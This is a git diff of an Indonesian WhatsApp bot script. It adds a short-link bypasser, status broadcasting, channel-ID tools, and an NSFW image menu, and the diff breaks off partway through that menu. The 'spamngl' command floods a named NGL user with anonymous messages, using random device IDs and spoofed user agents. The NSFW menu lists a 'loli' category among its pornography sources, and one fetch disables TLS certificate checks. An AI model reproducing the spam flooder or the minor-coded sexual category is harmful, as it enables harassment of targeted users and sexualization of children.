@@ -12,10 +12,15 @@ const fs = require('fs');
 const os = require('os');
 const qs = require('qs');
 const util = require('util');
+const P = require("pino");
 const jimp = require('jimp');
 const path = require('path');
 const https = require('https');
 const axios = require('axios');
+const puppeteer = require('puppeteer-core');
+const { JSDOM } = require("jsdom");
+const tough = require("tough-cookie");
+const { wrapper } = require("axios-cookiejar-support");
 const chalk = require('chalk');
 const yts = require('yt-search');
 const ytdl = require('ytdl-core');
@@ -28,6 +33,7 @@ const google = require('googlethis');
 const similarity = require('similarity');
 const PDFDocument = require('pdfkit');
 const webp = require('node-webpmux');
+const FormData = require('form-data');
 const ffmpeg = require('fluent-ffmpeg');
 const speed = require('performance-now');
 const didYouMean = require('didyoumean');
@@ -37,7 +43,10 @@ const translate = require('translate-google-api');
 const { Akinator, AkinatorAnswer } = require('aki-api');
 const PhoneNum = require('awesome-phonenumber');
 const { exec, spawn, execSync } = require('child_process');
-const { BufferJSON, WA_DEFAULT_EPHEMERAL, generateWAMessageFromContent, proto, getBinaryNodeChildren, generateWAMessageContent, generateWAMessage, prepareWAMessageMedia, areJidsSameUser, getContentType } = require('baileys');
+const { BufferJSON, WA_DEFAULT_EPHEMERAL, generateWAMessageFromContent, proto, getBinaryNodeChildren, generateWAMessageContent, generateWAMessage, prepareWAMessageMedia, areJidsSameUser, getContentType, jidNormalizedUser, eventMessage } = require('baileys');
+//const { groupStatusMessage } = require('@denzy-official/baileys');
+const { tmpdir } = require('os');
+const { join } = require('path');
 
 const menfesTimeouts = new Map();
 const TicTacToe = require('./lib/tictactoe');
@@ -52,8 +61,13 @@ const { cmdAdd, cmdDel, cmdAddHit, addExpired, getPosition, getExpired, getStatu
 const { rdGame, iGame, tGame, gameSlot, gameCasinoSolo, gameSamgongSolo, gameMerampok, gameBegal, daily, buy, setLimit, addLimit, addMoney, setMoney, transfer, Blackjack, SnakeLadder } = require('./lib/game');
 const { pinterest, wallpaper, remini, wikimedia, hitamkan, yanzGpt, mediafireDl, ringtone, styletext, instagramDl, tiktokDl, facebookDl, instaStalk, telegramStalk, tiktokStalk, genshinStalk, instaStory, bk9Ai, spotifyDl, ytMp4, ytMp3, NvlGroup, quotedLyo, youSearch, gptLogic, savetube, simi, geminiAi } = require('./lib/screaper');
 const { unixTimestampSeconds, generateMessageTag, processTime, webApi, getRandom, getBuffer, fetchJson, runtime, clockString, sleep, isUrl, getTime, formatDate, formatp, jsonformat, reSize, toHD, logic, generateProfilePicture, bytesToSize, errorCache, normalize, getSizeMedia, parseMention, getGroupAdmins, readFileTxt, readFileJson, getHashedPassword, generateAuthToken, cekMenfes, generateToken, batasiTeks, randomText, isEmoji, getTypeUrlMedia, pickRandom, convertTimestampToDate, getAllHTML, tarBackup } = require('./lib/function');
+const { FajarNews, BBCNews, metroNews, CNNNews, iNews, KumparanNews, TribunNews, DailyNews, DetikNews, OkezoneNews, CNBCNews, KompasNews, SindoNews, TempoNews, IndozoneNews, AntaraNews, RepublikaNews, VivaNews, KontanNews, MerdekaNews, KomikuSearch, AniPlanetSearch, KomikFoxSearch, KomikStationSearch, MangakuSearch, KiryuuSearch, KissMangaSearch, KlikMangaSearch, PalingMurah, LayarKaca21, AminoApps, Mangatoon, WAModsSearch, Emojis, CoronaInfo, JalanTikusMeme, Cerpen, Quotes, Couples, Darkjokes } = require("dhn-api");
 
-module.exports = naze = async (naze, m, msg, store) => {
+const loadPluginsCommand = require("./control/plugins.js")
+
+const owners = JSON.parse(fs.readFileSync("./src/data/owner.json"))
+
+module.exports = naze = async (naze, m, msg, store, functions) => {
 	const botNumber = naze.decodeJid(naze.user.id);
 	const ownerNumber = db?.set?.[botNumber]?.owner?.map(x => x.id) || owner;
 	
@@ -86,7 +100,7 @@ module.exports = naze = async (naze, m, msg, store) => {
 		const text = q = args.join(' ')
 		const mime = (quoted.msg || quoted).mimetype || ''
 		const qmsg = (quoted.msg || quoted)
-		const author = db?.set?.[botNumber]?.author || 'Nazedev';
+		const author = db?.set?.[botNumber]?.author || 'Neodev';
 		const packname = db?.set?.[botNumber]?.packname || 'Bot WhatsApp';
 		const hari = moment.tz('Asia/Jakarta').locale('id').format('dddd');
 		const tanggal = moment.tz('Asia/Jakarta').locale('id').format('DD/MM/YYYY');
@@ -133,6 +147,168 @@ module.exports = naze = async (naze, m, msg, store) => {
 		const isLimit = db.users[m.sender] ? (db.users[m.sender].limit > 0) : false
 		const isPremium = isCreator || checkStatus(m.sender, premium) || false
 		const isNsfw = m.isGroup ? db.groups[m.chat].nsfw : false
+		
+		const fakelocation = {
+  key: { participant: "0@s.whatsapp.net", remoteJid: m.chat },
+  message: {
+    eventMessage: {
+      name: "Hello World",
+      description: "yume native",
+      joinLink: "https://call.whatsapp.com/video/yumevtc"
+    }
+  }
+}
+		
+		// ======= bypass short url helper =======
+const jar = new tough.CookieJar();
+const http = wrapper(axios.create({
+  headers: {
+    "User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120 Safari/537.36",
+    Referer: "https://google.com/",
+    Accept: "text/html,application/xhtml+xml,application/xml;q=0.9,*/*;q=0.8"
+  },
+  maxRedirects: 0,
+  validateStatus: (s) => s < 400 || s === 301 || s === 302,
+  timeout: 20000,
+  jar
+}));
+
+function parseHtmlForRedirect(html, base) {
+  if (!html) return null;
+  // meta refresh
+  const metaMatch = html.match(/<meta[^>]*http-equiv=["']?refresh["']?[^>]*content=["']?\s*\d+\s*;\s*url=([^"'>]+)["']?/i);
+  if (metaMatch) return new URL(metaMatch[1], base).toString();
+  // anchor with continue/skip
+  const aMatch = html.match(/<a[^>]+href=["']([^"']+)["'][^>]*>(?:\s*continue|\s*click here|\s*skip)/i);
+  if (aMatch) return new URL(aMatch[1], base).toString();
+  // window.location / location.href
+  const jsLocation = html.match(/(?:window|location)\.(?:href|replace)\s*\(\s*["']([^"']+)["']\s*\)/i);
+  if (jsLocation) return new URL(jsLocation[1], base).toString();
+  const assignMatch = html.match(/location\.href\s*=\s*["']([^"']+)["']/i);
+  if (assignMatch) return new URL(assignMatch[1], base).toString();
+  // fallback absolute link
+  const anyLink = html.match(/href=["'](https?:\/\/[^"']+)["']/i);
+  if (anyLink) return anyLink[1];
+  return null;
+}
+
+async function genericHandler(url) {
+  try {
+    // HEAD first (some providers respond with redirect on HEAD)
+    try {
+      const headRes = await http.head(url);
+      if (headRes.status >= 300 && headRes.status < 400 && headRes.headers.location) {
+        return new URL(headRes.headers.location, url).toString();
+      }
+    } catch (e) {
+      // ignore and continue
+    }
+
+    // GET to inspect body
+    const res = await http.get(url, { maxRedirects: 0, validateStatus: s => s < 500 });
+    if (res.status >= 300 && res.status < 400 && res.headers.location) {
+      return new URL(res.headers.location, url).toString();
+    }
+    const html = res.data || "";
+    const parsed = parseHtmlForRedirect(html, url);
+    if (parsed) return parsed;
+
+    // try using jsdom heuristics
+    try {
+      const dom = new JSDOM(html);
+      const anchors = Array.from(dom.window.document.querySelectorAll("a[href]"));
+      for (const a of anchors) {
+        const txt = (a.textContent || "").toLowerCase();
+        if (txt.includes("continue") || txt.includes("klik") || txt.includes("skip")) {
+          return new URL(a.href, url).toString();
+        }
+      }
+      if (anchors.length) return new URL(anchors[0].href, url).toString();
+    } catch (e) {
+      // ignore jsdom errors
+    }
+
+    return null;
+  } catch (err) {
+    return null;
+  }
+}
+
+/** Simplified ouo handler (tweak if ouo flow berubah) */
+async function ouoHandler(url) {
+  try {
+    const parsed = new URL(url);
+    const base = `${parsed.protocol}//${parsed.hostname}`;
+    const res = await http.get(url, { maxRedirects: 0, validateStatus: s => s < 500 });
+    if (res.status >= 300 && res.status < 400 && res.headers.location) {
+      return new URL(res.headers.location, base).toString();
+    }
+    const html = res.data || "";
+    // token detection
+    const tokenMatch = html.match(/name=["']?token["']?\s+value=["']([^"']+)["']/i)
+      || html.match(/data-token=["']([^"']+)["']/i);
+    const token = tokenMatch ? tokenMatch[1] : null;
+    const id = parsed.pathname.split("/").filter(Boolean).pop();
+    const goPath = `/go/${id}`;
+
+    if (token) {
+      try {
+        const postRes = await http.post(base + goPath, `token=${encodeURIComponent(token)}`, {
+          headers: { "Content-Type": "application/x-www-form-urlencoded", Referer: url },
+          maxRedirects: 0,
+          validateStatus: s => s < 500
+        });
+        if (postRes.status >= 300 && postRes.status < 400 && postRes.headers.location) {
+          return new URL(postRes.headers.location, base).toString();
+        }
+      } catch (e) {
+        // fallback to generic parsing
+      }
+    }
+
+    const parsedFallback = parseHtmlForRedirect(html, url);
+    if (parsedFallback) return parsedFallback;
+    return null;
+  } catch (e) {
+    return null;
+  }
+}
+
+const hostHandlers = {
+  "ouo.io": ouoHandler,
+  "ouo.press": ouoHandler,
+  // tambahkan handler domain lain di sini jika perlu
+};
+
+async function bypassShortUrl(inputUrl) {
+  const debug = { original: inputUrl };
+  try {
+    let url = inputUrl.trim();
+    if (!/^https?:\/\//i.test(url)) url = "http://" + url;
+    const parsed = new URL(url);
+    const host = parsed.hostname.replace(/^www\./, "").toLowerCase();
+    debug.host = host;
+
+    if (hostHandlers[host]) {
+      const res = await hostHandlers[host](url);
+      if (res) return { ok: true, url: res, debug };
+    }
+
+    const generic = await genericHandler(url);
+    if (generic) return { ok: true, url: generic, debug };
+
+    // as last resort, try allowing redirects server-side
+    try {
+      const follow = await http.get(url, { maxRedirects: 5 });
+      const finalUrl = follow.request && follow.request.res && follow.request.res.responseUrl;
+      if (finalUrl && finalUrl !== url) return { ok: true, url: finalUrl, debug };
+    } catch (e) { /* ignore */ }
+
+    return { ok: false, error: "Could not extract destination URL", debug };
+  } catch (err) {
+    return { ok: false, error: err.message, debug };
+  }
+}
 		
 		// Fake
 		const fkontak = {
@@ -739,6 +915,136 @@ module.exports = naze = async (naze, m, msg, store) => {
 		}
 		
 		
+		
+		
+		
+		
+		
+		//=============================================//
+//fungsi total plugin, fitur, dan user di banned 
+const getPluginStats = () => {
+  const baseDir = path.join(process.cwd(), "plugins");
+
+  if (!fs.existsSync(baseDir)) {
+    return {
+      totalCategory: 0,
+      totalFiles: 0,
+      data: []
+    };
+  }
+
+  const folders = fs.readdirSync(baseDir).filter(f =>
+    fs.statSync(path.join(baseDir, f)).isDirectory()
+  );
+
+  const result = [];
+  let totalFiles = 0;
+
+  for (const folder of folders) {
+    const folderPath = path.join(baseDir, folder);
+    const files = fs.readdirSync(folderPath).filter(f => f.endsWith(".js"));
+    totalFiles += files.length;
+    result.push({
+      category: folder,
+      count: files.length
+    });
+  }
+
+  return {
+    totalCategory: folders.length,
+    totalFiles,
+    data: result
+  };
+};
+
+let code = fs.readFileSync("./naze.js", "utf8");
+code = code.replace(/\/\/.*$/gm, "");
+code = code.replace(/\/\*[\s\S]*?\*\//gm, "");
+const regex = /case\s+['"`]([^'"`]+)['"`]\s*:/g;
+const matches = [];
+let match;
+while ((match = regex.exec(code))) {
+    matches.push(match[1]);
+}
+const totalFitur = matches.length;
+
+//=============================================//
+const groupMetadata = m?.isGroup ? await naze.groupMetadata(m.chat).catch(() => ({})) : {};
+const groupName = m?.isGroup ? groupMetadata.subject || '' : '';
+const participants = m?.isGroup ? groupMetadata.participants?.map(p => {
+            let admin = null;
+            if (p.admin === 'superadmin') admin = 'superadmin';
+            else if (p.admin === 'admin') admin = 'admin';
+            return {
+                id: p.id || null,
+                jid: p.jid || null,
+                admin,
+                full: p
+            };
+        }) || []: [];
+const groupOwner = m?.isGroup ? participants.find(p => p.admin === 'superadmin')?.jid || '' : '';
+const groupAdmins = participants.filter(p => p.admin === 'admin' || p.admin === 'superadmin').map(p => p.jid || p.id);
+
+const isBotAdmin = groupAdmins.includes(botNumber);
+const isAdmin = groupAdmins.includes(m.sender);
+
+//=============================================//
+const fakeMsg = { key: { fromMe: false, participant: "0@s.whatsapp.net", ...(m.chat ? { remoteJid: "status@broadcast" } : {}) }, message: { "pollCreationMessageV3": { "name": `${prefix + command}`, "options": [ { "optionName": "1" }, { "optionName": "2" } ], "selectableOptionsCount": 1 }}};
+
+const replyC = m.replyC = async (teks) => {
+  return naze.sendMessage(m.chat, {
+    text: `${teks}`,
+    mentions: [m.sender],
+    contextInfo: {
+      externalAdReply: {
+        title: `—${author} 🎧`,
+        body: `what about me?`,
+        thumbnailUrl: global.fake.thumbnailUrl,
+        sourceUrl: "https://t.me/Putra_zu",
+      }
+    }
+  }, { quoted: fakeMsg });
+};
+
+const reply = m.reply;
+const isGroup = m.isGroup;
+const example = (teks) => {
+return `Cara pengguna:\n*${prefix+command}* ${teks}`
+}
+
+//=============================================//
+const handleData = { 
+text, args, isCmd, mime, qmsg, isCreator, isGroup, command, fakeMsg, reply, replyC, owners, example, totalFitur, prefix, isBotAdmin, isAdmin, getPluginStats 
+}
+if (isCmd) {
+await loadPluginsCommand(m, naze, command, handleData)
+}
+
+//=============================================//
+if (isCmd) {
+const from = m.key.remoteJid
+const chatType = from.endsWith("@g.us") ? "group" : "private"
+const status = isOwner ? "owner" : "free user"
+
+//console.log(chalk.white.bold("\n┌ • Message Detected :"), chalk.green.bold(prefix+command),chalk.white.bold("\n│ • Chat In :"), chalk.yellow.bold(chatType),chalk.white.bold("\n│ • Status :"), chalk.red.bold(status),chalk.white.bold("\n│ • Name :"), chalk.cyan.bold(m.pushName),chalk.white.bold("\n└ • Sender :"), chalk.blue.bold(m.sender) )
+}
+		
+		
+		
+		
+		
+		
+		
+		
+		
+		
+		
+		
+		
+		
+		
+		
+		
 		switch(fileSha256 || command) {
 			// Tempat Add Case
 			case '19rujxl1e': {
@@ -1088,6 +1394,105 @@ module.exports = naze = async (naze, m, msg, store) => {
 				}
 			}
 			break
+    case 'upstatuswa':
+    case 'upstatus':
+    case 'gcsw':
+    case 'upwsgc':
+    case 'upswtag': {
+      if (!isOwner) return reply(mess.owner)
+      let argsText = text.split(',').map(a => a.trim())
+      if (argsText.length < 2) return m.reply(`Contoh: ${command} idgrup, teks`)
+
+      let target = argsText[0]
+      let caption = argsText.slice(1).join(',')
+
+      if (!quoted) return m.reply(`Kutip pesan seperti gambar, video, atau audio dengan caption ${command}`)
+
+      if (quoted.mtype === "audioMessage") {
+        let audioData = await quoted.download()
+        naze.sendStatusMention({
+            audio: audioData,
+            mimetype: 'audio/mp4',
+            ptt: true
+          },
+          [target]
+        )
+      }
+
+      if (quoted.mtype === "imageMessage") {
+        let imageData = await quoted.download()
+        naze.sendStatusMention({
+            image: imageData,
+            caption: caption || ''
+          },
+          [target]
+        )
+      }
+
+      if (quoted.mtype === "videoMessage") {
+        let videoData = await quoted.download()
+        naze.sendStatusMention({
+            video: videoData,
+            caption: caption || ''
+          },
+          [target]
+        )
+      }
+      m.reply('Sukses mengirim status mention!')
+    }
+    break
+			case "upsw2": {
+                // owner
+                if (isCreator) {
+                    const statusJidList = [
+                        jidNormalizedUser(naze.user.id),
+                        ...Object.values(store.contacts)
+                            .filter(v => v.isContact)
+                            .map(v => v.id)
+                    ];
+                    const colors = ["#7ACAA7", "#6E257E", "#5796FF", "#7E90A4", "#736769", "#57C9FF", "#25C3DC", "#FF7B6C", "#55C265", "#FF898B", "#8C6991", "#C69FCC", "#B8B226", "#EFB32F", "#AD8774", "#792139", "#C1A03F", "#8FA842", "#A52C71", "#8394CA", "#243640"];
+                    const color = pickRandom(colors);
+                    const fonts = [0, 1, 2, 6, 7, 8, 9, 10];
+                    if (!quoted.isMedia) {
+                        const text = quoted.text || "";
+                        if (!text) return m.reply("Please enter text to be used as WhatsApp status!");
+                        await naze.sendMessage(
+                            "status@broadcast",
+                            { text },
+                            {
+                                backgroundColor: color,
+                                textArgb: 0xffffffff,
+                                font: fonts[Math.floor(Math.random() * colors.length)],
+                                statusJidList
+                            }
+                        );
+                    } else if (/audio/.test(quoted.msg.mimetype)) {
+                        await naze.sendMessage(
+                            "status@broadcast",
+                            {
+                                audio: await quoted.download(),
+                                mimetype: "audio/mp4",
+                                ptt: true,
+                                waveform: [100, 0, 100, 0, 100, 0, 100]
+                            },
+                            { backgroundColor: color, statusJidList }
+                        );
+                    } else {
+                        const type = /image/.test(quoted.msg.mimetype) ? "image" : /video/.test(quoted.msg.mimetype) ? "video" : false;
+                        if (!type) return m.reply("The file type you want to use as WhatsApp status is not supported!");
+                        await naze.sendMessage(
+                            "status@broadcast",
+                            {
+                                [type]: await quoted.download(),
+                                caption: m.text || m.quoted?.body || ""
+                            },
+                            { statusJidList }
+                        );
+                    }
+                    await m.reply(`Up status whatsapp to : ${statusJidList.length} Contact`);
+                } else return m.reply("owner");
+            }
+      break;
 			case 'addcase': {
 				if (!isCreator) return m.reply(mess.owner)
 				if (!text && !text.startsWith('case')) return m.reply('Masukkan Casenya!')
@@ -1289,7 +1694,7 @@ module.exports = naze = async (naze, m, msg, store) => {
 			}
 			break
 			case 'donasi': case 'donate': {
-				m.reply('Donasi Dapat Melalui Url Dibawah Ini :\nhttps://saweria.co/naze')
+				m.reply('Donasi Dapat Melalui Url Dibawah Ini :\nhttps://saweria.co/NeoBot')
 			}
 			break
 			
@@ -1548,6 +1953,75 @@ module.exports = naze = async (naze, m, msg, store) => {
 				await m.reply('List Online:\n\n' + online.map(v => setv + ' @' + v.replace(/@.+/, '')).join`\n`, { mentions: online }).catch((e) => m.reply('Sedang Tidak Ada Yang Online..'))
 			}
 			break
+			
+			//gc  Menu
+			case "cekidch": case "idch": {
+        if (!text) return m.reply(example("linkchnya"))
+        if (!text.includes("https://whatsapp.com/channel/")) return m.reply("Link tautan tidak valid")
+        let result = text.split('https://whatsapp.com/channel/')[1]
+        let res = await naze.newsletterMetadata("invite", result)
+        let teks = `
+* *ID :* ${res.id}
+* *Nama :* ${res.name}
+* *Total Pengikut :* ${res.subscribers}
+* *Status :* ${res.state}
+* *Verified :* ${res.verification == "VERIFIED" ? "Terverifikasi" : "Tidak"}
+`
+
+        const msg = generateWAMessageFromContent(  
+    m.chat,  
+    {  
+      viewOnceMessage: {  
+        message: {  
+          messageContextInfo: {  
+            deviceListMetadata: {},  
+            deviceListMetadataVersion: 2,  
+          },  
+          interactiveMessage: {  
+            body: { text: teks },  
+            footer: { text: "© Mifinfinity-MD" },  
+            nativeFlowMessage: {  
+              buttons: [  
+                {  
+                  name: "cta_copy",  
+                  buttonParamsJson: `{"display_text": "COPY ID CHANNEL","copy_code": "${res.id}"}`,  
+                },  
+              ],  
+            },  
+          },  
+        },  
+      },  
+    },  
+    { quoted: m }  
+  );  
+        await naze.sendButtonMsg(m.chat, {
+          text: teks,
+          footer: "Klik tombol di bawah untuk menyalin ID Channel",
+          buttons: [
+              {
+                  buttonId: `.copyid ${res.id}`,
+                  buttonText: { displayText: "📋 Salin ID Channel" },
+                  type: 1
+              }
+          ],
+          headerType: 1
+        }, { quoted: m })
+        await naze.relayMessage(msg.key.remoteJid, msg.message, { messageId: msg.key.id }); 
+        }
+        break
+			
+			case "idgc": case "cekidgc": {
+        if (!m.isGroup) return Reply(mess.group)
+        m.reply(m.chat)
+      }
+      break
+      
+      case "copyid": {
+        let id = text.trim()
+        if (!id) return m.reply("ID Channel tidak ditemukan.")
+        return m.reply(`ID Channel berhasil disalin!\n\n\`\`\`${id}\`\`\``)
+      }
+      break
 			
 			// Bot Menu
 			case 'owner': case 'listowner': {
@@ -1980,7 +2454,7 @@ module.exports = naze = async (naze, m, msg, store) => {
 				m.reply(mess.wait)
 				let media = await quoted.download()
 				let audio = await toAudio(media, 'mp4')
-				await m.reply({ document: audio, mimetype: 'audio/mpeg', fileName: `Convert By Naze Bot.mp3`})
+				await m.reply({ document: audio, mimetype: 'audio/mpeg', fileName: `Convert By Neo Bot.mp3`})
 			}
 			break
 			case 'tovn': case 'toptt': case 'tovoice': {
@@ -2409,6 +2883,122 @@ module.exports = naze = async (naze, m, msg, store) => {
 				})
 			}
 			break
+			case "spamngl": {
+        if (!text) return reply(`*Example:* ${prefix + command} ussername|message|count`);
+    
+        const parts = text.split('|');
+        if (parts.length < 3) return reply(`Incorrect format! Example: ${prefix + command} username|message|count`);
+    
+        const username = parts[0].trim();
+        const messageText = parts[1].trim();
+        const messageCount = parseInt(parts[2].trim(), 10);
+
+        if (!username || !messageText || !messageCount || messageCount < 1) {
+            return reply("Enter all parameters correctly. Count must be a positive number.");
+        }
+
+        await reply(`[🍃] Starting NGL spam to ${username} as much as  ${messageCount} message...`);
+
+        let sentCount = 0;
+        let failedCount = 0;
+        const CONCURRENCY_LIMIT = 5;
+
+        async function sendMessage(message, index) {
+            const deviceId = crypto.randomUUID();
+            const url = 'https://ngl.link/api/submit';
+        
+            const headers = {
+                'User-Agent': `Mozilla/5.0 (Linux; Android ${Math.floor(Math.random() * 5) + 8}; itel P661N)`,
+                'Content-Type': 'application/x-www-form-urlencoded',
+                'Origin': 'https://ngl.link',
+                'Referer': `https://ngl.link/${username}`,
+            };
+
+            const body = `username=${encodeURIComponent(username)}&question=${encodeURIComponent(message)}&deviceId=${encodeURIComponent(deviceId)}`;
+
+            try {
+                const response = await fetch(url, {
+                    method: 'POST',
+                    headers: headers,
+                    body: body
+                });
+
+                if (response.ok) {
+                    return { success: true, status: response.status };
+                } else {
+                    return { success: false, status: response.status };
+                }
+            } catch (error) {
+                return { success: false, status: 'Error' };
+            }
+        }
+
+        async function runSpam() {
+            const total = messageCount;
+            let completed = 0;
+
+            while (completed < total) {
+                const currentTasks = [];
+                for (let i = 0; i < CONCURRENCY_LIMIT && completed < total; i++) {
+                    currentTasks.push(sendMessage(messageText, completed));
+                    completed++;
+                }
+
+                const results = await Promise.all(currentTasks);
+
+                results.forEach(result => {
+                    if (result.success) {
+                        sentCount++;
+                    } else {
+                        failedCount++;
+                    }
+                });
+
+                if (completed < total) {
+                    await new Promise(resolve => setTimeout(resolve, 1000));
+                }
+            }
+
+            return reply(`Finished!\nTotal sent: ${total}\nSucceed: ${sentCount}\nFail: ${failedCount}`);
+        }
+
+        try {
+            await runSpam();
+        } catch (error) {
+            console.error(error);
+        reply("error njir: " + error.message);
+        }
+      }
+      break
+      
+      case "bypass":
+case "shortbypass": {
+  if (!q) return (m.reply ? await m.reply("Masukkan URL") : await naze.sendMessage(m.chat, { text: "Masukkan URL" }, { quoted: m }));
+  await (m.reply ? m.reply("Mencoba bypass...") : naze.sendMessage(m.chat, { text: "Mencoba bypass..." }, { quoted: m })).catch(()=>{});
+  const result = await bypassShortUrl(q).catch(e => ({ ok: false, error: e.message }));
+  if (result.ok) {
+    const out = `✅ Success\nOriginal: ${q}\nDestination: ${result.url}`;
+    // prefer naze.sendMessage if available, otherwise fallback to m.reply
+    if (typeof naze !== "undefined" && naze.sendMessage) {
+      await naze.sendMessage(m.chat, { text: out }, { quoted: m }).catch(() => {});
+    } else if (m.reply) {
+      await m.reply(out);
+    } else {
+      console.log(out);
+    }
+  } else {
+    const errMsg = `❌ Gagal: ${result.error || "unknown"}\nNote: beberapa shortener butuh browser automation (puppeteer).`;
+    if (typeof naze !== "undefined" && naze.sendMessage) {
+      await naze.sendMessage(m.chat, { text: errMsg }, { quoted: m }).catch(()=>{});
+    } else if (m.reply) {
+      await m.reply(errMsg);
+    } else {
+      console.log(errMsg, result.debug || "");
+    }
+  }
+  break;
+}
+
 			case 'bass': case 'blown': case 'deep': case 'earrape': case 'fast': case 'fat': case 'nightcore': case 'reverse': case 'robot': case 'slow': case 'smooth': case 'tupai': {
 				try {
 					let set;
@@ -3113,6 +3703,538 @@ module.exports = naze = async (naze, m, msg, store) => {
 				}
 			}
 			break
+			
+			//nsfw menu
+			case 'nsfw': {
+			  if (isGroup) return m.reply(mess.private)
+			  if (!isPremium) return m.reply(mess.prem)
+  try {
+    const args = (text || '').trim().split(/\s+/)
+    const sub = args.shift()?.toLowerCase()
+    const kategori = args.join(' ').toLowerCase()
+
+    if (!sub) return naze.sendMessage(m.chat, {
+      text: `⚠️ Gunakan format:\n\n${prefix + command} <kategori>\n\n╭──❍「 *KATEGORI* 」❍\n│${setv} ${prefix}random <Random List>\n│${setv} ${prefix}hentai\n│${setv} ${prefix}waifu\n│${setv} ${prefix}paptt\n│${setv} ${prefix}stiker\n│${setv} ${prefix}h2\n╰──────❍`
+    }, { quoted: m })
+
+    // react
+    await naze.sendMessage(m.chat, { react: { text: '🔞', key: m.key } })
+    await naze.sendMessage(m.chat, { react: { text: '💦', key: m.key } })
+    await naze.sendMessage(m.chat, { react: { text: '✅', key: m.key } })
+
+    // configs
+    const tempDir = path.join(process.cwd(), 'database', 'sampah')
+    if (!fs.existsSync(tempDir)) fs.mkdirSync(tempDir, { recursive: true })
+
+    // api maps
+    const apiMap = {
+      wecchi: 'https://api.nekolabs.my.id/random/waifuim/ecchi',
+      hentai: 'https://api.nekolabs.my.id/random/waifuim/hentai',
+      rule34: 'https://api.nekolabs.my.id/random/rule34',
+      futa: 'https://api.nekolabs.my.id/random/nsfwhub/futa',
+      sblowjob: 'https://api.sxtream.xyz/dewasa/blowjob',
+      wfaizuri: 'https://api.nekolabs.my.id/random/waifuim/paizuri',
+      whentai: 'https://api.nekolabs.my.id/random/waifuim/hentai',
+      wmaid: 'https://api.nekolabs.my.id/random/waifuim/maid',
+      wmilf: 'https://api.nekolabs.my.id/random/waifuim/milf',
+      wneko: 'https://api.sxtream.xyz/dewasa/neko',
+      woppai: 'https://api.nekolabs.my.id/random/waifuim/oppai',
+      woral: 'https://api.nekolabs.my.id/random/waifuim/oral',
+      ass: 'https://api.nekolabs.my.id/random/waifuim/ass',
+      boobs: 'https://api.nekolabs.my.id/random/waifuim/boobs'
+    }
+
+    const fantoxList = [
+      'genshin','swimsuit','schoolswimsuit','white','barefoot','touhou','gamecg','hololive','uncensored',
+      'sunglasses','glasses','weapon','shirtlift','chain','fingering','flatchest','torncloth','bondage','demon',
+      'wet','pantypull','headdress','headphone','tie','anusview','shorts','stokings','topless','beach','bunnygirl',
+      'bunnyear','idol','vampire','gun','maid','bra','nobra','bikini','whitehair','blonde','pinkhair','bed','ponytail',
+      'nude','dress','underwear','foxgirl','uniform','skirt','sex','sex2','sex3','breast','tail','spreadpussy',
+      'tears','seethrough','breasthold','drunk','fateseries','spreadlegs','openshirt','headband','food','close','tree',
+      'nipples','erectnipples','horns','greenhair','wolfgirl','catgirl','loli'
+    ]
+    const randomKategori = ['*Random List*:\n1.genshin\n2.swimsuit\n3.schoolswimsuit\n4.white\n5.barefoot\n6.touhou\n7.gamecg\n8.hololive\n9.uncensored\n10.sunglasses\n11.glasses\n12.weapon\n13.shirtlift\n14.chain\n15.fingering\n16.flatchest\n17.torncloth\n18.bondage\n19.demon\n20.wet\n21.pantypull\n22.headdress\n23.headphone\n24.tie\n25.anusview\n26.shorts\n27.stokings\n28.topless\n29.beach\n30.bunnygirl\n31.bunnyear\n32.idol\n33.vampire\n34.gun\n35.maid\n36.bra\n37.nobra\n38.bikini\n39.whitehair\n40.blonde\n41.pinkhair\n42.bed\n43.ponytail\n44.nude\n45.dress\n46.underwear\n47.foxgirl\n48.uniform\n49.skirt\n50.sex\n51.sex2\n52.sex3\n53.breast\n54.tail\n55.spreadpussy\n56.tears\n57.seethrough\n58.breasthold\n59.drunk\n60.fateseries\n61.spreadlegs\n62.openshirt\n63.headband\n64.food\n65.close\n66.tree\n67.nipples\n68.erectnipples\n69.horns\n70.greenhair\n71.wolfgirl\n72.catgirl\n73.loli']
+
+    const nsfw2List = ['blowjob','neko','trap','waifu']
+    const nsfw2Kategori = ['*h2 List*:\n1.blowjob\n2.neko\n3.trap\n4.waifu']
+
+    // ===== STIKER (sankavolereii) =====
+    if (sub === 'stiker' || sub === 'sticker' || sub === 's') {
+      const agent = new https.Agent({ rejectUnauthorized: false });
+      const api = 'https://www.sankavolereii.my.id/random/nsfw?apikey=planaai'
+      const res = await fetch(api, { agent }).catch(e => {
+        throw new Error(`Gagal ambil dari sankavolereii: ${e.message}`)
+      })
+      if (!res.ok) throw new Error('Gagal ambil dari sankavolereii')
+      const contentType = (res.headers.get('content-type') || '').toLowerCase()
+      const buffer = Buffer.from(await res.arrayBuffer())
+
+      const tmpInputBase = join(tempDir, `${m.sender}_${Date.now()}`)
+      const tmpOutput = join(tempDir, `${m.sender}_sticker.webp`)
+
+      try {
+        if (contentType.includes('gif')) {
+          fs.writeFileSync(tmpInputBase + '.gif', buffer)
+          // gif -> webp animated
+          execSync(`ffmpeg -y -i "${tmpInputBase}.gif" -vf "scale=512:512:force_original_aspect_ratio=decrease,fps=15" -loop 0 -an -vsync 0 "${tmpOutput}"`)
+          await naze.sendAsSticker(m.chat, tmpOutput, m, { packname, author, animated: true })
+          fs.unlinkSync(tmpInputBase + '.gif')
+        } else if (contentType.includes('mp4') || contentType.includes('video')) {
+          fs.writeFileSync(tmpInputBase + '.mp4', buffer)
+          execSync(`ffmpeg -y -i "${tmpInputBase}.mp4" -vf "scale=512:512:force_original_aspect_ratio=decrease,fps=15" -loop 0 -an -vsync 0 -t 00:00:08 "${tmpOutput}"`)
+          await naze.sendAsSticker(m.chat, tmpOutput, m, { packname, author, animated: true })
+          fs.unlinkSync(tmpInputBase + '.mp4')
+        } else if (contentType.includes('image')) {
+          fs.writeFileSync(tmpInputBase + '.png', buffer)
+          execSync(`ffmpeg -y -i "${tmpInputBase}.png" -vf "scale=512:512:force_original_aspect_ratio=decrease" -loop 0 -an -vsync 0 "${tmpOutput}"`)
+          await naze.sendAsSticker(m.chat, tmpOutput, m, { packname, author })
+          fs.unlinkSync(tmpInputBase + '.png')
+        } else {
+          throw new Error('Media tidak dikenali (stiker).')
+        }
+      } finally {
+        if (fs.existsSync(tmpOutput)) fs.unlinkSync(tmpOutput)
+      }
+      return
+    }
+
+    // ===== FANTOX RANDOM =====
+    if (sub === 'random') {
